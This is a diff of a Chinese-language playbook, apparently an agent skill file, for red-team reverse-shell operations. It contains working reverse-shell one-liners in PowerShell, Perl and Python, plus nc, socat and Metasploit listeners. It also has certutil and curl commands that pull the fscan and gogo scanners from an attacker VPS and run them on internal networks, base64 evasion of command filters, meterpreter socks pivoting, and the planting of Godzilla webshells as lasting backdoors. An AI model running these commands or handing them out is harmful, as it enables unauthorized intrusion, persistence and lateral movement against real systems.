@@ -12,9 +12,12 @@ enabled: true
 > 首次由 `bash $DSH_HOME/redteam/setup.sh` 写入 `$DSH_HOME/.env`。每条命令前先 source 一次：
 > ```bash
 > set -a; . "$DSH_HOME/.env" 2>/dev/null || . "$HOME/.dsh/.env"; set +a
-> VPS_USER="${REDTEAM_VPS_USER:-ubuntu}"; VPS="$REDTEAM_VPS_HOST"
+> VPS_USER="${REDTEAM_VPS_USER:-ubuntu}"; VPS="$REDTEAM_VPS_HOST"; VPS_PORT="${REDTEAM_VPS_PORT:-22}"
 > ```
 > 没配过就跑一次 `setup.sh`（技能 `redteam-setup`），它同时会验证 SSH 连通性与载荷服务。
+> 只有密码没有私钥时：`.env` 里配 `REDTEAM_VPS_PASS`（需本机 `apt install sshpass`），本技能所有
+> `ssh -i …` / `scp -i …` 命令改为 `sshpass -p "$REDTEAM_VPS_PASS" ssh …`（去掉 `-i` 参数，其余不变）。
+> SSH 是非标端口时：`.env` 里配 `REDTEAM_VPS_PORT`（默认 22），本技能 `ssh` 命令加 `-p "$VPS_PORT"`、`scp` 加 `-P "$VPS_PORT"`。
 
 **命令执行 ≠ 会话**。一次性的 `?cmd=whoami` 只能证明有洞，不能持续操作。本技能负责把"能执行命令"
 变成**稳定、可交互、可复用**的回连会话，并投递后续载荷（马、隧道、扫描器）。
@@ -23,25 +26,42 @@ enabled: true
 
 | 项 | 值 |
 | --- | --- |
-| VPS | `$REDTEAM_VPS_HOST`（SSH 端口 22，私钥 `$DSH_HOME/redteam/toolkit/vps/id_rsa`） |
-| 载荷分发 | `http://$REDTEAM_VPS_HOST:9100/`（fscan/gogo/冰蝎马/哥斯拉马已同步） |
+| VPS | `$REDTEAM_VPS_HOST`（SSH 端口 `$REDTEAM_VPS_PORT`，留空＝22；私钥 `$DSH_HOME/redteam/toolkit/vps/id_rsa`） |
+| 载荷分发 | `http://$REDTEAM_VPS_HOST:9100/`（用 `vps.sh serve 9100` 起，gogo/fscan/哥斯拉马已同步） |
 | 监听端口段 | `9000-9999` |
 | 会话管理 | `tmux`（监听必须跑在 tmux 里，否则断开即丢） |
-| 本机工具 | `nc`、`socat`、`msfconsole` 6.5.3（`exploit/multi/handler`、`exploit/multi/script/web_delivery` 已验证存在） |
+| 本机工具 | 监听三级兜底：`msfconsole` 6.5.3 → `nc`/`socat` → `python3`（见下；`exploit/multi/handler`、`exploit/multi/script/web_delivery` 已验证存在） |
 
-配套技能：`vps-reverse-shell`（VPS 登录与监听的具体操作）、`webshell-toolkit`（落地冰蝎/哥斯拉马）。
+配套技能：`vps-reverse-shell`（VPS 登录与监听的具体操作）、`webshell-toolkit`（落地哥斯拉马）。
 
-## 一、选型：什么时候用哪个
+## 一、监听与投递快照（按可用性三级兜底）
 
-| 场景 | 用法 |
-| --- | --- |
-| **临时验证**（只想跑一条命令看回显） | `nc -lvnp <port>` + 目标侧 bash/python 反弹，够用就走 |
-| **要长期操作 / 传文件 / 开隧道**（**主力**） | **MSF `multi/handler`**（自动重连、可升级 meterpreter、能开 socks） |
-| **目标只能出 HTTP(S)** | `web_delivery`（MSF 生成一行命令，目标主动拉 payload） |
-| **Windows 目标、要稳** | MSF handler + `shell_to_meterpreter` 升级 |
-| **需要把内网流量代理回来** | 拿到 shell 后**不是**用 shell 代理，而是落地 WebShell → `suo5-tunnel`（见技能） |
+| 优先级 | 监听方式 | 说明 |
+| --- | --- | --- |
+| 1 | `msfconsole` 的 `exploit/multi/handler` | 有 MSF 就用它（自动重连、可升级 meterpreter、能开 socks） |
+| 2 | `nc -lvnp <port>` / `socat` 一行监听 | 没有 MSF 时就地起，最省事 |
+| 3 | `python3` 一行 socket 监听 | 连 `nc`/`socat` 都没有时的最后兜底 |
 
-## 二、MSF handler（推荐主力）
+- **载荷投递统一用 `vps.sh serve 9100`**：VPS 上 `$DSH_HOME/redteam/toolkit/vps/vps.sh serve 9100` 起 HTTP 分发，目标侧 `curl http://$REDTEAM_VPS_HOST:9100/<载荷>` 拉取。
+- **走第 2/3 级兜底必须写明"会话断了不自动重连"**：`nc`/`socat`/`python3` 都没有自动重连，SSH 断线或目标抖动即失，交付时要说清。
+
+### 第 2 级：nc / socat 一行监听
+```bash
+tmux new -s handler
+nc -lvnp 9001                                            # 最简单
+socat file:`tty`,raw,echo=0 tcp-listen:9001,reuseaddr     # 全 TTY，能拿到 PTY
+```
+
+### 第 3 级：python3 一行 socket
+```bash
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",9001));s.listen(1);c,a=s.accept();[os.dup2(c.fileno(),f) for f in (0,1,2)];subprocess.call(["/bin/sh","-i"])'
+```
+
+> 这两级都**不自动重连**：目标掉线要重新投递反弹命令。监听同样必须跑在 tmux 里。
+
+> 需要把内网流量代理回来时**不要**用 shell 自身代理——落地 WebShell 后按技能 `tunnel-selection` 建隧道。
+
+## 二、MSF handler（有 MSF 时）
 
 ```bash
 # 1) 在 VPS 的 tmux 里起监听（本机/VPS 都行，看回连方向）
@@ -79,9 +99,10 @@ perl -e 'use Socket;$i="<IP>";$p=<PORT>;socket(S,PF_INET,SOCK_STREAM,getprotobyn
 # Windows - powershell（注意转义与执行策略）
 powershell -nop -w hidden -c "$c=New-Object Net.Sockets.TCPClient('<IP>',<PORT>);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$r2=$r+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length)}"
 # Windows - certutil 下载载荷后执行
-certutil -urlcache -split -f http://$REDTEAM_VPS_HOST:9100/fscan.exe C:\Windows\Temp\f.exe && C:\Windows\Temp\f.exe -h 10.0.0.0/24
+certutil -urlcache -split -f http://$REDTEAM_VPS_HOST:9100/fscan.exe C:\Windows\Temp\f.exe && C:\Windows\Temp\f.exe -h 10.0.0.0/24 -nobr -nopoc -t 100 -time 3
 # Linux - curl/wget 下载载荷
-curl -s http://$REDTEAM_VPS_HOST:9100/gogo -o /tmp/gogo && chmod +x /tmp/gogo && /tmp/gogo -i 10.0.0.0/24 -m ss
+curl -s http://$REDTEAM_VPS_HOST:9100/gogo -o /tmp/gogo && chmod +x /tmp/gogo && /tmp/gogo -i 10.0.0.0/24 --ping --af
+curl -s http://$REDTEAM_VPS_HOST:9100/fscan -o /tmp/fscan && chmod +x /tmp/fscan && /tmp/fscan -h 10.0.0.0/24 -nobr -nopoc -t 100 -time 3
 ```
 
 **编码绕过**：命令里有空格/引号被拦时，base64 编码后解：
@@ -121,7 +142,7 @@ msf6 > set VERSION 5
 msf6 > exploit -j
 # 之后 proxychains 指向 127.0.0.1:1080 即可进内网
 ```
-> ⚠️ 记分口径：**只有自己 VPS 上的代理不算隧道**。通过 meterpreter autoroute 打到的内网目标属于
+> ⚠️ **只有自己 VPS 上的代理不算隧道、不算边界突破**。通过 meterpreter autoroute 打到的内网目标属于
 > `entry_kind=target-agent`（经目标已控进程转发），登记 `redteam_tunnel_add` 时必须说清目标侧那一端。
 
 ## 六、纪律（必须遵守）
@@ -135,12 +156,12 @@ msf6 > exploit -j
 
 ## 七、输出与落库（强制）
 
-1. **拿到回连会话立刻记分**：`redteam_score_hit`（`server-host` / `server-host`），`evidence` 写「资产｜shell 类型与权限」（如 `10.0.0.5｜root shell（uid=0）`）。
+1. **拿到回连会话即拿到服务器权限**（证据写「资产｜shell 类型与权限」，如 `10.0.0.5｜root shell（uid=0）`）。
 2. **会话落库**：`redteam_access_add`（`method=reverse-shell`，写清 `target`、`user`、`privilege`、监听地址与端口）。
 3. **隧道落库**（若通过它进了内网）：`redteam_tunnel_add`，`entry_kind` 必须说清目标侧那一端
    （`target-outbound`=目标反弹/目标跑 frp 客户端、`target-http`=经目标 WebShell 的 suo5、`target-agent`=经目标已控进程转发），
    然后 `redteam_session_check` 实测连通性。
 4. 每个关键动作 `redteam_chain_add`：`stage_code=internet`（互联网侧拿权限）/ `boundary`（搭隧道）/ `internal`，
    `tool` 写**实际命令原文**（含完整反弹命令或 MSF 配置），`result` 写回显摘要（如 `uid=0(root) gid=0(root)`）。
-5. **交付给用户能复用的入口**：优先落地**冰蝎马/哥斯拉马**（技能 `webshell-toolkit`）——用户能在控制台直连操作；
+5. **交付给用户能复用的入口**：落地**哥斯拉马**（技能 `webshell-toolkit`）——用户能在控制台直连操作；
    临时反弹会话要说明"这是一次性会话，非交付入口"。
